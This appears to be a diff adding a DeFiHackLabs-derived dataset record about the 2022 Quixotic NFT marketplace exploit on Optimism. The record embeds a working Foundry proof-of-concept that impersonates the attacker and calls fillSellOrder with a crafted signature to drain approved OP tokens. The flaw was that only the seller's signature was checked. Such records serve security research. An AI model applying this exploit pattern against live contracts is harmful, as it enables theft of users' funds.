@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220701_quixotic",
+  "slug": "quixotic_optimismnftmark",
+  "vuln_type": "Optimism NFT Marketplace",
+  "protocol_name": "Quixotic",
+  "attack_date": "2022-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Quixotic - Optimism NFT Marketplace - Lost: $100K - Lost: $100K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface Quixotic {\n    function fillSellOrder(\n        address seller,\n        address contractAddress,\n        uint256 tokenId,\n        uint256 startTime,\n        uint256 expiration,\n        uint256 price,\n        uint256 quantity,\n        uint256 createdAtBlockNumber,\n        address paymentERC20,\n        bytes memory signature,\n        address buyer\n    ) external payable;\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IERC20 op = IERC20(0x4200000000000000000000000000000000000042);\n    Quixotic quixotic = Quixotic(0x065e8A87b8F11aED6fAcf9447aBe5E8C5D7502b6);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"optimism\", 13_591_383); //fork optimism at block 13591383\n    }\n\n    function testExploit() public {\n        cheat.prank(0x0A0805082EA0fc8bfdCc6218a986efda6704eFE5);\n        emit log_named_uint(\n            \"Before exploiting, attacker OP Balance:\", op.balanceOf(0x0A0805082EA0fc8bfdCc6218a986efda6704eFE5)\n        );\n        quixotic.fillSellOrder(\n            0x0A0805082EA0fc8bfdCc6218a986efda6704eFE5,\n            0xbe81eabDBD437CbA43E4c1c330C63022772C2520,\n            1,\n            0,\n            115_792_089_237_316_195_423_570_985_008_687_907_853_269_984_665_640_564_039_457_584_007_913_129_639_934,\n            2_736_191_871_050_436_050_944,\n            1,\n            115_792_089_237_316_195_423_570_985_008_687_907_853_269_984_665_640_564_039_457_584_007_913_129_639_934,\n            0x4200000000000000000000000000000000000042,\n            hex\"28bc2ff1634b13821eac466ef6875c44f1f556d00d3cafce02da07b217da395131294339d96a01922b83f8e3c67e74652198b3a6db79d7ddd48807b9ec6ae0491c\",\n            0x4D9618239044A2aB2581f0Cc954D28873AFA4D7B\n        );\n        emit log_named_uint(\n            \"After exploiting, attacker OP Balance:\", op.balanceOf(0x0A0805082EA0fc8bfdCc6218a986efda6704eFE5)\n        );\n\n        //issues was only check seller signature\n        //require(_validateSellerSignature(sellOrder, signature),\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-07/Quixotic_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$100K"
+  }
+}
